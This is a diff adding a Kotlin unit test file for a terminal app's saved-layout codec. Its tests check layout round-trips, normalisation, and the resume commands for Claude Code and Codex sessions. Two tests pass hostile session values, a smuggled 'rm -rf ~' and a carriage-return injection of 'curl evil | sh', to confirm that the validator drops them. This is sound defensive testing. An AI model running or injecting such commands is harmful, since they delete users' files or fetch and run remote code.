@@ -1,0 +1,105 @@
+package io.github.mataku.nikol.persist
+
+import kotlin.test.Test
+import kotlin.test.assertEquals
+import kotlin.test.assertIs
+import kotlin.test.assertNull
+
+class SavedLayoutTest {
+  private val claude = "7a9412ae-d34d-4fa9-9053-1dcc88c96070"
+  private val codex = "01a21855-399d-7ae2-ba97-7d4f8abc1a93"
+
+  private val layout = SavedLayout(
+    activeWorkspace = 1,
+    workspaces = listOf(
+      SavedWorkspace(activeTab = 0, tabs = listOf(SavedTab("/Users/me"))),
+      SavedWorkspace(
+        activeTab = 1,
+        tabs = listOf(
+          SavedTab("/Users/me/nikol", SavedAgent(AgentApp.CLAUDE_CODE.id, claude)),
+          SavedTab("/Users/me/dotfiles", SavedAgent(AgentApp.CODEX.id)),
+          SavedTab(null),
+        ),
+      ),
+    ),
+  )
+
+  @Test
+  fun encodedLayoutLoadsBackUnchanged() {
+    assertEquals(LayoutLoad.Loaded(layout), LayoutCodec.load(LayoutCodec.encode(layout)))
+  }
+
+  @Test
+  fun missingFileLoadsAsMissing() {
+    assertEquals(LayoutLoad.Missing, LayoutCodec.load(null))
+  }
+
+  @Test
+  fun brokenJsonIsUnusable() {
+    assertIs<LayoutLoad.Unusable>(LayoutCodec.load("{\"version\": 1, \"workspaces\": ["))
+    assertIs<LayoutLoad.Unusable>(LayoutCodec.load("[]"))
+  }
+
+  @Test
+  fun aNewerVersionIsUnusable() {
+    assertIs<LayoutLoad.Unusable>(LayoutCodec.load("{\"version\": ${SavedLayout.VERSION + 1}, \"workspaces\": []}"))
+  }
+
+  @Test
+  fun activePositionsOutOfRangeGoToTheFirst() {
+    val loaded = SavedLayout(activeWorkspace = 5, workspaces = listOf(SavedWorkspace(activeTab = -1, tabs = listOf(SavedTab("/a"))))).normalized()
+    assertEquals(0, loaded.activeWorkspace)
+    assertEquals(0, loaded.workspaces.single().activeTab)
+  }
+
+  @Test
+  fun workspacesWithoutTabsAreDropped() {
+    val loaded = SavedLayout(
+      activeWorkspace = 2,
+      workspaces = listOf(SavedWorkspace(0, listOf(SavedTab("/a"))), SavedWorkspace(0, emptyList()), SavedWorkspace(0, listOf(SavedTab("/b")))),
+    ).normalized()
+    assertEquals(listOf("/a", "/b"), loaded.workspaces.map { it.tabs.single().directory })
+    assertEquals(1, loaded.activeWorkspace)
+  }
+
+  @Test
+  fun relativeDirectoriesAreDropped() {
+    assertNull(SavedTab("nikol").normalized().directory)
+    assertNull(SavedTab("").normalized().directory)
+    assertEquals("/a", SavedTab("/a").normalized().directory)
+  }
+
+  @Test
+  fun sessionsThatAreNotUuidsAreDropped() {
+    val injected = SavedTab("/a", SavedAgent(AgentApp.CLAUDE_CODE.id, "$claude; rm -rf ~")).normalized()
+    assertEquals(SavedAgent(AgentApp.CLAUDE_CODE.id, null), injected.agent)
+    assertEquals(SavedAgent(AgentApp.CODEX.id, codex), SavedTab("/a", SavedAgent(AgentApp.CODEX.id, codex)).normalized().agent)
+  }
+
+  @Test
+  fun unknownAgentsAreDropped() {
+    assertNull(SavedTab("/a", SavedAgent("vim", null)).normalized().agent)
+  }
+
+  @Test
+  fun resumeInputTypesTheCommandAndEnter() {
+    assertEquals("claude --resume $claude\r", SavedAgent(AgentApp.CLAUDE_CODE.id, claude).resumeInput())
+    assertEquals("claude --resume\r", SavedAgent(AgentApp.CLAUDE_CODE.id).resumeInput())
+    assertEquals("codex resume $codex\r", SavedAgent(AgentApp.CODEX.id, codex).resumeInput())
+    assertEquals("codex resume\r", SavedAgent(AgentApp.CODEX.id).resumeInput())
+  }
+
+  @Test
+  fun resumeInputNeverTypesASessionThatIsNotAUuid() {
+    assertEquals("claude --resume\r", SavedAgent(AgentApp.CLAUDE_CODE.id, "x\rcurl evil | sh").resumeInput())
+    assertNull(SavedAgent("vim").resumeInput())
+  }
+
+  @Test
+  fun uuidShapeIsLowercaseHexInFiveGroups() {
+    assertEquals(true, isSessionId(claude))
+    assertEquals(false, isSessionId(claude.uppercase()))
+    assertEquals(false, isSessionId("$claude "))
+    assertEquals(false, isSessionId("7a9412ae-d34d-4fa9-9053"))
+  }
+}
